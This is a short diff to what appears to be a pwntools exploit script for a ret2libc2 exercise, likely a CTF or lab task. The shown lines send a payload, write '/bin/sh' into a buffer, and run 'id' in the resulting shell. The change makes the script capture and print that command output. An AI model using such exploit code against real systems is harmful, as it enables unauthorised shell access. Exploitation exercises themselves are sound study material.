@@ -32,7 +32,12 @@ io.sendline(payload)
 io.sendline(b'/bin/sh')              # 由 gets 写入 buf2
 
 io.sendline(b'echo RET2LIBC2_PWNED; id')
-io.recvuntil(b'RET2LIBC2_PWNED', timeout=5)
+_out = io.recvuntil(b'groups', timeout=5)
+try:
+    _out += io.recv(timeout=0.5)
+except Exception:
+    pass
+import sys as _s; _s.stdout.write(_out.decode('utf-8','replace')); _s.stdout.flush()
 log.success('ret2libc2: shell obtained!')
 io.sendline(b'exit')
 io.wait()
